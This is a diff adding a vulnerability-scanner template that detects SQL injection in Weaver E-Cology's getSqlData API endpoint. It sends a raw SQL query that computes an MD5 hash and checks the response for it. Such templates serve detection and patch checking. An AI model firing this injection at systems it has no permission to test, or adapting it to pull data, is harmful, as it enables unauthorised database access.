@@ -1,0 +1,28 @@
+id: weaver-ecology-getsqldata-sqli
+info:
+  name: Weaver E-Cology `getsqldata` - SQL Injection
+  severity: high
+  tags:
+  - ecology
+  - weaver
+  - oa
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Api/portal/elementEcodeAddon/getSqlData?sql=select%20substring(sys.fn_sqlvarbasetostr(hashbytes(''MD5'',''{{num}}'')),3,32)'
+  - '{{BaseURL}}/Api/portal/elementEcodeAddon/getSqlData?sql='
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5(num)}}'
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '{"api_status":'
+    - '"status":true}'
